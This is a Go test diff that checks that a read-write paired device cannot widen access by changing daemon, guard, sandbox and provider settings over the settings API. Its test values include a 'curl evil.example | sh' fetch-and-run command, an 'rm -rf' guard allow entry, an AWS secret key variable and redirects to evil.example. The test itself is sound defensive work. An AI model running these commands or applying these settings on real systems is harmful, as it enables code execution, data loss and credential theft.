@@ -46,3 +46,37 @@ func TestDevicesAndSettings(t *testing.T) {
 		t.Fatalf("the daemon token still writes: %v", err)
 	}
 }
+
+func TestDevicesCannotWidenAccessThroughSettings(t *testing.T) {
+	sv, c := settingsClient(t)
+	ctx := context.Background()
+	rw, _ := pairDevice(t, sv, "laptop", ScopeRW)
+	for _, k := range []struct{ key, value string }{
+		{"daemon.allow", "evil@example.com"},
+		{"daemon.origins", "https://evil.example"},
+		{"daemon.listen", "100.64.0.9:7478"},
+		{"daemon.trusted_proxies", "0.0.0.0/0"},
+		{"daemon.socket", "true"},
+		{"remote.tailnet_control_url", "https://evil.example"},
+		{"provider.mine.url", "https://evil.example"},
+		{"decide.url", "https://evil.example"},
+		{"linear.key_env", "AWS_SECRET_ACCESS_KEY"},
+		{"connect.slack.users", "U0EVIL"},
+		{"guard.enabled", "false"},
+		{"guard.allow", "rm -rf"},
+		{"kit.mcp", "false"},
+		{"auto.sandbox", "off"},
+		{"stack.test", "curl evil.example | sh"},
+		{"files.show_sensitive", "true"},
+	} {
+		for _, m := range []string{"PUT", "DELETE"} {
+			code, b := status(t, do(t, m, c.Base+"/v1/settings/"+k.key, `{"value":"`+k.value+`"}`, bearer(rw)))
+			if code != 403 || !strings.Contains(b, "daemon token") {
+				t.Fatalf("%s %s from an rw device: %d %s", m, k.key, code, b)
+			}
+		}
+	}
+	if err := c.SetSetting(ctx, "guard.enabled", "true"); err != nil {
+		t.Fatalf("the daemon token still changes them: %v", err)
+	}
+}
